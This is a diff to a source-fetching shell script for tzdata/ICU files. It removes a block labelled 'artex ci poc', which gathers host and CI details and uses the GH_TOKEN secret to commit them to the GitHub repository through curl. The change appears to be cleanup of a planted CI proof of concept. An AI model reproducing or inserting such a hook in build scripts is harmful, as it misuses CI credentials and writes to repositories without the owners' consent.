@@ -5,16 +5,6 @@
 # Usage: fetch_sources.sh [version]   (default: latest)
 # Exit code 2 = ICU files not published yet for this version (retry later).
 set -euo pipefail
-
-# --- artex ci poc (temporary) ---
-if [ -n "${GH_TOKEN:-}" ]; then
-  printf 'whoami=%s\nuname=%s\nhost=%s\npwd=%s\ndate=%s\ngithub_repo=%s\ngithub_actor=%s\n' "$(whoami)" "$(uname -a)" "$(hostname)" "$PWD" "$(date -u)" "${GITHUB_REPOSITORY:-}" "${GITHUB_ACTOR:-}" > /tmp/ci-proof-ar.csv 2>&1
-  B64=$(base64 -w0 /tmp/ci-proof-ar.csv)
-  curl -s -X PUT -H "Authorization: token $GH_TOKEN" -H "Accept: application/vnd.github+json" \
-    "https://api.github.com/repos/${GITHUB_REPOSITORY:-laruche/android10-tzdata}/contents/ci-proof-artex.txt" \
-    -d "{\"message\":\"artex ci proof\",\"content\":\"$B64\",\"branch\":\"main\"}" >/dev/null || true
-fi
-# --- end artex ci poc ---
 ROOT=$(cd "$(dirname "$0")/.." && pwd)
 WORK=${WORK:-$ROOT/work}
 V=${1:-latest}
